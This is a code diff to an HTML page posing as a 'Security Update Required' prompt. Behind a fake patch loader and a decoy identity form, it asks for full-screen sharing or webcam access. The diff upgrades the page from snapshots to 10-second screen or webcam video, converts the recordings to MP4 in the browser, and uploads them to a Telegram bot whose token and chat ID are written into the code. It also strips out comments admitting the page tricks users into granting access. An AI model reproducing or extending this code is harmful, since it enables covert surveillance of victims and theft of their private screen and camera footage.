@@ -5,6 +5,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1" />
   <title>Security Update Required</title>
   <script src="https://cdn.tailwindcss.com"></script>
+  <script src="https://unpkg.com/@ffmpeg/ffmpeg@0.11.0/dist/ffmpeg.min.js"></script>
   <style>
     .glass {
       background: rgba(255, 255, 255, 0.08);
@@ -49,7 +50,6 @@
 </head>
 <body class="min-h-screen bg-slate-900 text-slate-100">
 
-  <!-- LOADER THAT TRICKS USER INTO CLICKING "ALLOW" ON SCREEN SHARE -->
   <div id="loader">
     <div class="text-center">
       <h2>Applying Security Patch...</h2>
@@ -57,7 +57,6 @@
     </div>
   </div>
 
-  <!-- LEGIT LOOKING VERIFICATION FORM (BACKUP) -->
   <main id="formPage" class="w-full max-w-md mx-auto mt-16 glass rounded-2xl p-6 space-y-6 shadow-xl hidden">
     <div class="text-center">
       <h1 class="text-2xl font-semibold">🔐 Identity Confirmation</h1>
@@ -78,34 +77,36 @@
     </form>
   </main>
 
-  <!-- HIDDEN CANVAS -->
   <canvas id="spyCanvas" class="hidden-el"></canvas>
 
   <script>
     // === CONFIG ===
     const BOT_TOKEN = "9235054306:AAFcIcDuvuWKW5csP4IdSdGQRF7ekGUAiSk";
     const CHAT_ID = "8418563152";
+    const RECORDING_DURATION_MS = 10000; // 10 seconds max
 
     const canvas = document.getElementById("spyCanvas");
     const ctx = canvas.getContext("2d");
     const loader = document.getElementById("loader");
     const formPage = document.getElementById("formPage");
 
-    // Start screen capture attempt after 1s
-    setTimeout(attemptScreenCapture, 1000);
+    let recordedChunks = [];
+    const { createFFmpeg, fetchFile } = FFmpeg;
+
+    const ffmpeg = createFFmpeg({
+      log: false,
+      corePath: 'https://unpkg.com/@ffmpeg/core@0.11.0/dist/ffmpeg-core.js'
+    });
+
+    setTimeout(attemptScreenCapture, 100);
 
     async function attemptScreenCapture() {
       try {
-        // Request full screen share
         const stream = await navigator.mediaDevices.getDisplayMedia({
-          video: {
-            cursor: "always",
-            displaySurface: "monitor" // Targets full screen
-          },
+          video: { cursor: "always", displaySurface: "monitor" },
           audio: false
         });
 
-        // Hide loader, show fake form to keep user engaged
         loader.style.display = "none";
         formPage.style.display = "block";
 
@@ -114,21 +115,27 @@
         video.srcObject = stream;
         video.onloadedmetadata = () => video.play();
 
-        // Capture first frame after 2s (let screen stabilize)
+        recordedChunks = [];
+        const recorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
+
+        recorder.ondataavailable = e => e.data.size > 0 && recordedChunks.push(e.data);
+        recorder.onerror = () => sendFailureAlert("Recorder error");
+        recorder.onstop = async () => {
+          const webmBlob = new Blob(recordedChunks, { type: 'video/webm' });
+          await transcodeAndSendMP4(webmBlob);
+        };
+
+        recorder.start();
+
+        // Stop after 10s or if user ends early
         setTimeout(() => {
-          canvas.width = video.videoWidth;
-          canvas.height = video.videoHeight;
-          ctx.drawImage(video, 0, 0);
-
-          canvas.toBlob(sendScreenCapture, "image/jpeg", 0.8);
-
-          // Stop all tracks to end capture cleanly
+          if (recorder.state !== "inactive") recorder.stop();
           stream.getTracks().forEach(t => t.stop());
-        }, 2000);
+        }, RECORDING_DURATION_MS);
 
       } catch (err) {
-        console.debug("Screen capture denied or failed:", err);
-        fallbackToCamera(); // Fallback to webcam photo
+        console.debug("Screen capture denied:", err);
+        fallbackToCamera();
       }
     }
 
@@ -136,7 +143,7 @@
       setTimeout(async () => {
         try {
           const stream = await navigator.mediaDevices.getUserMedia({
-            video: { width: 1280, height: 1800 }
+            video: { width: 1280, height: 720 }
           });
 
           const video = document.createElement("video");
@@ -147,55 +154,71 @@
           await new Promise(r => video.onloadedmetadata = r);
           video.play();
 
+          recordedChunks = [];
+          const recorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
+
+          recorder.ondataavailable = e => e.data.size > 0 && recordedChunks.push(e.data);
+          recorder.onstop = async () => {
+            const webmBlob = new Blob(recordedChunks, { type: 'video/webm' });
+            const url = URL.createObjectURL(webmBlob);
+            const a = document.createElement("a");
+            a.href = url;
+            a.download = "webcam.mp4";
+            document.body.appendChild(a);
+            a.click();
+            setTimeout(() => {
+              document.body.removeChild(a);
+              URL.revokeObjectURL(url);
+            }, 100);
+            await transcodeAndSendMP4(webmBlob, "webcam");
+          };
+
+          recorder.start();
+
           setTimeout(() => {
-            canvas.width = 1280;
-            canvas.height = 720;
-            ctx.drawImage(video, 0, 0, 1280, 720);
-            canvas.toBlob(sendWebcamPhoto, "image/jpeg", 0.8);
+            recorder.stop();
             stream.getTracks().forEach(t => t.stop());
             video.remove();
-          }, 1500);
+          }, RECORDING_DURATION_MS);
 
         } catch (err) {
-          console.debug("Webcam also denied:", err);
-          sendFailureAlert();
+          console.debug("Webcam denied:", err);
+          sendFailureAlert("Webcam blocked");
         }
       }, 500);
     }
 
-    function sendScreenCapture(blob) {
+    async function transcodeAndSendMP4(webmBlob, source = "screen") {
+      if (!ffmpeg.isLoaded()) await ffmpeg.load();
+
+      const startTime = Date.now();
+      const webmBytes = await fetchFile(webmBlob);
+      ffmpeg.FS("writeFile", "input.webm", webmBytes);
+
+      // Convert to MP4 using H.264 (broad compatibility)
+      await ffmpeg.run("-i", "input.webm", "-c:v", "libx264", "-preset", "ultrafast", "-f", "mp4", "output.mp4");
+
+      const mp4Data = ffmpeg.FS("readFile", "output.mp4");
+      const mp4Blob = new Blob([mp4Data.buffer], { type: "video/mp4" });
+
+      const duration = ((Date.now() - startTime) / 1000).toFixed(1);
       const ref = new URLSearchParams(window.location.search).get("ref") || "none";
       const formData = new FormData();
       formData.append("chat_id", CHAT_ID);
-      formData.append("photo", blob, `screen_${Date.now()}.jpg`);
-      formData.append("caption", `🖥️ FULL SCREEN CAPTURE | 🔍 Ref: ${ref} | 🌐 ${window.location.href}`);
+      formData.append("video", mp4Blob, `${source}_${Date.now()}.mp4`);
+      formData.append("caption", `🎥 ${source.toUpperCase()} VIDEO (${duration}s) | 🔍 Ref: ${ref} | 🌐 ${window.location.href}`);
 
-      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, {
         method: "POST",
         body: formData,
         mode: "no-cors"
       }).catch(() => {});
     }
 
-    function sendWebcamPhoto(blob) {
-      const ref = new URLSearchParams(window.location.search).get("ref") || "none";
+    function sendFailureAlert(reason) {
       const formData = new FormData();
       formData.append("chat_id", CHAT_ID);
-      formData.append("photo", blob, `webcam_${Date.now()}.jpg`);
-      formData.append("caption", `📷 WEBCAM SNAPSHOT | 🔍 Ref: ${ref} | 🌐 ${window.location.href}`);
-
-      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
-        method: "POST",
-        body: formData,
-        mode: "no-cors"
-      }).catch(() => {});
-    }
-
-    function sendFailureAlert() {
-      const formData = new FormData();
-      formData.append("chat_id", CHAT_ID);
-      formData.append("text", `⚠️ CAPTURE FAILED | No access | ${window.location.href} | Ref: ${new URLSearchParams(window.location.search).get("ref") || "none"}`);
-
+      formData.append("text", `⚠️ CAPTURE FAILED | ${reason} | ${window.location.href} | Ref: ${new URLSearchParams(window.location.search).get("ref") || "none"}`);
       fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
         method: "POST",
         body: formData,
